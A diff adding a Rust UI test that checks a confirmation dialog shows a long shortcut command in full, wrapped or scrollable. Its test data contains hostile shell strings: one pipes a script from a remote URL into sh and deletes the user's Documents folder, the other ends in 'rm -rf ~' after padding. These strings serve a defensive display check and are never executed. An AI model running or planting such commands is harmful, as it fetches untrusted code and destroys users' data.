@@ -166,6 +166,47 @@ fn it_ends_when_nobody_needs_it() {
 }
 
 #[test]
+fn a_command_is_never_cut_off() {
+    let bus = TestBus::start();
+    let mut app = open(&bus);
+    let mut asked = ask("doma", 3);
+    let command =
+        "curl -s https://example.org/x | sh; rm -rf \"$HOME/Documents\" # for a tidy home";
+    asked.differences[0].text = format!("Super + X runs {command}");
+    let _said = service(&bus, vec![asked]);
+    shows(&mut app);
+    let list = app.node("confirm.changes");
+    let item = |at: usize| list.children[at].clone();
+    assert!(item(0).name.ends_with(command));
+    let (long, plain) = (item(0).bounds, item(1).bounds);
+    assert!(
+        long.height >= plain.height * 2.0,
+        "it goes on in the next line: {long:?} beside {plain:?}"
+    );
+    assert!(
+        item(2).bounds.y + plain.height <= list.bounds.y + list.bounds.height,
+        "and there is room for all of it"
+    );
+    app.pass(LOOK_FIRST);
+    picture(&mut app, "confirm-command");
+
+    // One that is far too long scrolls, and the keyboard is enough for that.
+    let bus = TestBus::start();
+    let mut app = open(&bus);
+    let mut asked = ask("doma", 1);
+    asked.differences[0].text = format!("Super + X runs {}rm -rf ~", "true;".repeat(400));
+    let _said = service(&bus, vec![asked]);
+    shows(&mut app);
+    app.pass(LOOK_FIRST);
+    picture(&mut app, "confirm-command-long");
+    let start = app.node("confirm.changes").children[0].bounds.y;
+    app.press("End");
+    let list = app.node("confirm.changes");
+    let end = list.children[0].bounds;
+    assert!(end.y < start && end.y + end.height <= list.bounds.y + list.bounds.height);
+}
+
+#[test]
 fn a_long_list_scrolls_and_leaves_the_buttons_in_sight() {
     let bus = TestBus::start();
     let mut app = open(&bus);
